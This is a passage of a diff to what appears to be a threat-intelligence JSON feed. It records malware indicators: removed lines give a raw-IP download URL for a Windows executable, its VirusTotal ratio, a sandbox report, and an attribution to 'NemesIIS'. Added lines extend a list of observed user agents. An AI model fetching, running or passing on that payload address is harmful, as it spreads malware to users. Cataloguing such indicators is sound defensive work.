-      "url": "http://160.119.71.49/bins/win.exe",
-      "virustotal": "4/69",
-      "sandbox_report": "https://tria.ge/261231-npg6bsts9k",
       "delivered_by": "NemesIIS"
     },
     {
@@ -168184,6 +168411,7 @@
     "Mozilla/5.0 (compatible; NemesIIS-PoC)",
     "Mozilla/5.0 (compatible; exact-ad/1.0)",
     "Mozilla/5.0 (compatible; nemesiis-poc)",
+    "Mozilla/5.0 (iPad; CPU OS 17_7_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4.1 Mobile/15E148 Safari/604.1",
     "Mozilla/5.0 (iPhone; CPU iPhone OS 10_3 like Mac OS X) AppleWebKit/602.1.50 (KHTML, like Gecko) CriOS/56.0.2924.75 Mobile/14E5239e YisouSpider/5.0 Safari/602.",
     "Mozilla/5.0 (iPhone; CPU iPhone OS 16_7_10 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Mobile/15E148 Safari/604.",
     "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.5 Mobile/15E148 Safari/604.",
